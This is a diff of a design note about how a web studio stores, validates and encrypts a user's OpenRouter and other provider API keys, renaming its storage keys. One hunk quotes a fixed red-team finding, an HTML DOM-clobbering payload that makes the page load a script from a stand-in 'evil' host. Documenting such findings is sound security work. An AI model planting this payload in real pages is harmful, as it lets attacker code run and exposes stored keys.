@@ -8,7 +8,7 @@ summary: The Studio's bring-your-own-key (BYOK) OpenRouter key had three silent 
 The Studio runs on the author's own OpenRouter key (BYOK, "bring your own key"). The
 key arrives through an OAuth sign-in (PKCE: the page stores a one-time *verifier*,
 OpenRouter returns a one-time *code*, and the two are exchanged for a key), lives in
-`localStorage` under `lattice-db-or-key`, and is spent by every AI surface. This note
+`localStorage` under `feybon-db-or-key`, and is spent by every AI surface. This note
 covers what happens at each stage when something goes wrong.
 
 ## 1. Sign-in: a failed return says so
@@ -51,7 +51,7 @@ cloud request failed, and nothing offered the fix.
 **Now.** Every call made with the stored key feeds its status to `noteOpenRouterStatus(status,
 key)` in `docs/src/lib/openrouter-key.js`: the adapter's `/auth/key` and `/chat/completions`
 calls, and the voice model's `/audio/speech` (`docs/src/playground/voice-model.js`). A **401**
-sets `lattice-db-or-key-invalid`; a later **2xx** with the same key clears it, so a one-off 401
+sets `feybon-db-or-key-invalid`; a later **2xx** with the same key clears it, so a one-off 401
 does not stick; each change fires `db-model-changed` once so live surfaces re-read. `availability().openRouterKeyInvalid` carries it to
 `useArchitectStatus`, and the Workspace AI tab replaces the connected row with
 "OpenRouter — key rejected · Reconnect".
@@ -82,7 +82,7 @@ it), `lib/openrouter-key.test.ts` and
 
 ## 3. One module reads the key
 
-**Before.** Four app modules named `lattice-db-or-key` and read it themselves: the model
+**Before.** Four app modules named `feybon-db-or-key` and read it themselves: the model
 adapter (`ai/architect-model.js`), the Studio read-aloud (`read-aloud.ts`), and the inline
 scripts of the `/libraries/suono` and `/libraries/cadenza` pages. Answering "what can read
 the author's key?" meant a repo-wide grep and trust that nobody had spelled it differently.
@@ -97,7 +97,7 @@ if any non-test file other than this module names the key. Tests may seed it by 
 test harnesses under `tools/` and `docs/e2e/` that inject a key into a headless browser are
 outside `docs/src` and are not app code.
 
-Measured: on `main`, `git grep -l lattice-db-or-key -- docs/src` lists 4 non-test files;
+Measured: on `main`, `git grep -l feybon-db-or-key -- docs/src` lists 4 non-test files;
 on this branch it lists 1.
 
 Not readers, and pinned so: every code path that sweeps storage (found by `localStorage.key(`:
@@ -109,7 +109,7 @@ present" pins the backup.
 
 The shipped bundle names the key in one chunk, `openrouter-key.*.js` (measured on the built
 site, 2026-11-06). Since 2026-11-08 the docs `build` keeps it that way: `docs/scripts/check-key-chunk.mjs`
-reads every `lattice-db-…` name from `openrouter-key.js` and fails the build if any of them appears in
+reads every `feybon-db-…` name from `openrouter-key.js` and fails the build if any of them appears in
 a second chunk under `dist/_astro` or in any HTML file (owner-approved; it runs inside the existing
 build step, so CI gained no job or step). It cannot see code that walks `localStorage` without naming
 a key, or that builds a key name from parts at runtime.
@@ -176,8 +176,8 @@ Three things the adversarial trio found, all fixed in this PR:
 
 - **A DOM-clobbering gadget (red team, HIGH).** The runtime took its own URL from
   `document.currentScript`, which a named element can override:
-  `<img name="currentScript" src="https://evil/x/lattice-runtime.js">`. It then built
-  `lattice-plugin-icons.js` and dagre URLs from it and inserted them with `createElement`, which
+  `<img name="currentScript" src="https://evil/x/feybon-runtime.js">`. It then built
+  `feybon-plugin-icons.js` and dagre URLs from it and inserted them with `createElement`, which
   `'strict-dynamic'` trusts. Reproduced in Chromium, Gecko and WebKit on markup the sanitizer had
   been bypassed for. `lib/runtime/index.js` now accepts only a real `HTMLScriptElement`; the same
   harness then loads nothing in any of the three.
@@ -347,7 +347,7 @@ voice) treats it as Cloud. Pinned by `architect.test.ts` › "saveOpenRouterKey"
 > calls `setStudioTier('auto')` — it selects that provider's chat model (owner decision 3) — and
 > removing the active direct key no longer returns the tier to OpenRouter: the selection stays and
 > reads "needs a key", because moving the author to another provider is the substitution the spine
-> removes. The provider in use is part of the chat selection record, not `lattice-db-provider`.
+> removes. The provider in use is part of the chat selection record, not `feybon-db-provider`.
 
 **Shipped (step 2): direct OpenAI, Anthropic and Gemini keys.** The API key tab has a provider
 picker (OpenRouter, OpenAI, Anthropic, Gemini; OpenRouter first and the default) and a list of
@@ -361,10 +361,10 @@ returns the tier to OpenRouter.
 > to OpenRouter: the selection stays and reads "needs a key"
 > (`2026-11-07-studio-model-spine.md` §7).
 
-- **Keys.** `lib/openrouter-key.js` holds one sealed slot per provider (`lattice-db-or-key`,
-  `lattice-db-openai-key`, `lattice-db-gemini-key`, `lattice-db-anthropic-key`), each with its
+- **Keys.** `lib/openrouter-key.js` holds one sealed slot per provider (`feybon-db-or-key`,
+  `feybon-db-openai-key`, `feybon-db-gemini-key`, `feybon-db-anthropic-key`), each with its
   own rejected mark, all sealed under the one AES-GCM key from §9. It also stores which provider
-  is in use (`lattice-db-provider`). It is still the only file under `docs/src` that names any of
+  is in use (`feybon-db-provider`). It is still the only file under `docs/src` that names any of
   them, so §3's one-reader property holds for all four. The OpenRouter API every caller used is
   unchanged.
 - **Check before store.** `saveProviderKey` (`api-key.ts`) refuses a key of the wrong shape
@@ -550,7 +550,7 @@ escapes a sandboxed frame (`2026-10-16-npm-plugin-threat-model.md` §5.3).
 information" on `openrouter-key.js`: encrypt the key before merge, rather than dismiss the alert.
 
 **Now.** `localStorage` holds an envelope, `v1:<iv>:<ciphertext>`, sealed with AES-GCM-256 under
-a **non-extractable** WebCrypto key kept in IndexedDB (`lattice-secrets` → `keys` →
+a **non-extractable** WebCrypto key kept in IndexedDB (`feybon-secrets` → `keys` →
 `openrouter-at-rest`). The browser can use that key; no code can read its bytes
 (`crypto.subtle.exportKey` refuses). `loadOpenRouterKey` opens the envelope once into memory, so
 every reader stays synchronous; the model adapter (`architect.ts` → `architectModel`) and the two
@@ -590,6 +590,6 @@ without §9 would send the ciphertext as the API key, and every request would fa
 the author connected again (the §2 mark would then show "key rejected · Reconnect"; nothing is
 spent). A rollback must therefore do one of two things: **keep a `v1:` reader** (revert the
 features but keep `openrouter-key.js`'s load/unseal path), or **clear the sealed value** on first
-load (`localStorage.removeItem('lattice-db-or-key')` when it starts with `v1:`) so the author is
+load (`localStorage.removeItem('feybon-db-or-key')` when it starts with `v1:`) so the author is
 asked to connect again instead of failing on every request. Graded as this PR's weakest axis by
 the card's checker, 2026-11-06.
